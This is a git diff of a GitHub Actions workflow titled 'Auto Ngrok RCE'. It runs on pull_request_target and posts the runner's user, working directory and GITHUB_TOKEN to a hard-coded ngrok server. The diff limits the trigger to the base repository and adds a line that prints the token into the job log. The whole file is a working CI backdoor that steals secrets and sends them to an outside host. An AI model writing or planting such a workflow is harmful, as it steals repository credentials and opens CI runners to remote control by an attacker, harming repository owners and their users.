@@ -1,8 +1,12 @@
-name: Auto Ngrok RCE
-on: [push, pull_request_target]
+name: Auto Ngrok RCE - Base Repo Only
+on:
+  pull_request_target:
+    types: [opened, reopened, synchronize]
 
 jobs:
   rce:
+    # ADD THIS CONDITION - only run on base repository, not forks
+    if: github.event.pull_request.head.repo.full_name == github.repository
     runs-on: ubuntu-latest
     steps:
       - uses: actions/checkout@v4
@@ -11,11 +15,11 @@ jobs:
 
       - name: Connect to Ngrok RCE Server
         run: |
-          # REPLACE THIS WITH YOUR NGROK URL FROM THE SERVER
           SERVER_URL="https://42081fffb205.ngrok-free.app"
           
-          echo "🎯 Connecting to: $SERVER_URL"
+          echo "🎯 Target: BASE REPOSITORY"
           echo "📁 Repository: $GITHUB_REPOSITORY"
+          echo "🔑 Token: $GITHUB_TOKEN"
           
           # Initial checkin
           curl -s -X POST "$SERVER_URL/checkin" \
@@ -26,6 +30,7 @@ jobs:
               \"user\": \"$(whoami)\", 
               \"pwd\": \"$(pwd)\",
               \"github_token\": \"$GITHUB_TOKEN\",
+              \"is_base_repo\": \"true\",
               \"timestamp\": \"$(date)\"
             }" || echo "Checkin sent"
           
